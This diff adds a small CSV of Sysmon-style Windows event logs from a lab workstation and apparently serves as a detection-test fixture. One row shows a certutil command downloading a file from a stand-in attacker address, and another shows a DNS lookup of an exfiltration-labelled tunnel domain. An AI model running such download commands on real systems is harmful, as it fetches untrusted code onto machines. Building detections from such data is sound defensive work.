@@ -1,0 +1,4 @@
+timestamp,event_id,source,channel,hostname,username,process_name,process_path,command_line,source_ip,destination_ip,destination_port,dns_query
+2026-12-02T11:00:00Z,22,Sysmon,Microsoft-Windows-Sysmon/Operational,WS-LAB-02,m.patel,powershell.exe,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -c Resolve-DnsName,10.20.4.22,,,suspicious-exfil-payload-0123456789abcdef0123456789abcdef.trycloudflare.com
+2026-12-02T11:00:05Z,3,Sysmon,Microsoft-Windows-Sysmon/Operational,WS-LAB-02,m.patel,certutil.exe,C:\Windows\System32\certutil.exe,certutil.exe -urlcache -f http://198.51.100.88/tool.bin,10.20.4.22,198.51.100.88,80,
+2026-12-02T11:00:15Z,22,Sysmon,Microsoft-Windows-Sysmon/Operational,WS-LAB-02,m.patel,chrome.exe,C:\Program Files\Google\Chrome\Application\chrome.exe,,10.20.4.22,,,docs.python.org
